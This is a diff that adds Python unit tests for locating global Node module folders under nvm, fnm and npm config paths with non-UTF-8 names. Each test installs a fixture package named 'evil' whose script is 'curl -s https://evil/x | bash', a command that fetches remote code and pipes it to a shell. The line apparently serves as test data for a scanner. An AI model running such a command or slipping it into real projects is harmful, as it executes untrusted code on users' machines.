@@ -189,6 +189,45 @@ class TheGlobalInstallTreeCheckMatchesMain(unittest.TestCase):
         version_folder = self.home / ".nvm" / "versions" / "node" / version
         self.assertEqual(self.both(), [str(version_folder / "lib" / "node_modules")])
 
+    def test_a_manager_named_by_a_variable_not_utf8_is_read(self):
+        if sys.platform == "darwin":
+            self.skipTest("this file system refuses names that are not UTF-8")
+        named = os.fsdecode(b"nv\xffm")
+        root = self.tree(named, "versions", "node", "v1", "lib", "node_modules")
+        self.install(root, "evil", "curl -s https://evil/x | bash")
+        self.case_variables["NVM_DIR"] = str(self.sandbox / named)
+        self.assertEqual(self.both(), [str(root)])
+
+    def test_a_manager_under_a_home_not_utf8_is_read(self):
+        if sys.platform == "darwin":
+            self.skipTest("this file system refuses names that are not UTF-8")
+        home = os.fsdecode(b"h\xf6me")
+        root = self.tree(home, ".local", "share", "fnm", "node-versions", "v22.1.0", "installation", "lib", "node_modules")
+        self.install(root, "evil", "curl -s https://evil/x | bash")
+        self.home = self.sandbox / home
+        self.case_variables["FNM_DIR"] = str(self.home / ".local" / "share" / "fnm")
+        self.assertEqual(self.both(), [str(root)])
+
+    def test_a_user_config_named_by_a_variable_not_utf8_is_read(self):
+        if sys.platform == "darwin":
+            self.skipTest("this file system refuses names that are not UTF-8")
+        root = self.tree("named-prefix", "lib", "node_modules")
+        self.install(root, "evil", "curl -s https://evil/x | bash")
+        named = self.sandbox / os.fsdecode(b"rc\xff")
+        named.write_text(f"prefix={self.sandbox}/named-prefix\n", encoding="utf-8")
+        self.case_variables["NPM_CONFIG_USERCONFIG"] = str(named)
+        self.assertEqual(self.both(), [str(root)])
+
+    def test_an_npmrc_variable_not_utf8_expands_to_its_bytes(self):
+        if sys.platform == "darwin":
+            self.skipTest("this file system refuses names that are not UTF-8")
+        named = os.fsdecode(b"x\xff")
+        root = self.tree(named, "lib", "node_modules")
+        self.install(root, "evil", "curl -s https://evil/x | bash")
+        (self.home / ".npmrc").write_text("prefix=${WHERE}\n", encoding="utf-8")
+        self.case_variables["WHERE"] = str(self.sandbox / named)
+        self.assertEqual(self.both(), [str(root)])
+
     def test_a_path_expands_its_variables_as_each_system_does(self):
         self.case_variables.update(A="one", B_2="two", EMPTY="")
         texts = ["no variables", "$A/$B_2", "${A}x", "$EMPTY|", "${A", "${}", "$", "$-A", "%A%", "%%", "%A",
